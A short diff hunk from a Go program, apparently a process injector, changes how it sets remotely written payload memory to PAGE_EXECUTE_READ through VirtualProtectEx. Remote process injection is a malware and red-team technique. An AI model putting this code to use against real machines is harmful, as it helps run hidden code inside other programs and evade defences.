@@ -170,7 +170,8 @@ func writeRemotePayload(proc windows.Handle, payload []byte) (uintptr, error) {
 	if int(written) != len(payload) {
 		return 0, fmt.Errorf("injector: short write to target (%d/%d)", written, len(payload))
 	}
-	if _, err := winapi.VirtualProtectEx(proc, remoteBase, uintptr(len(payload)), uint32(windows.PAGE_EXECUTE_READ)); err != nil {
+	var oldProtect uint32
+	if err := windows.VirtualProtectEx(proc, remoteBase, uintptr(len(payload)), uint32(windows.PAGE_EXECUTE_READ), &oldProtect); err != nil {
 		return 0, fmt.Errorf("injector: protect payload: %w", err)
 	}
 	// Bootstrap flushes again after mapping its sections, too late to cover its own first instruction.
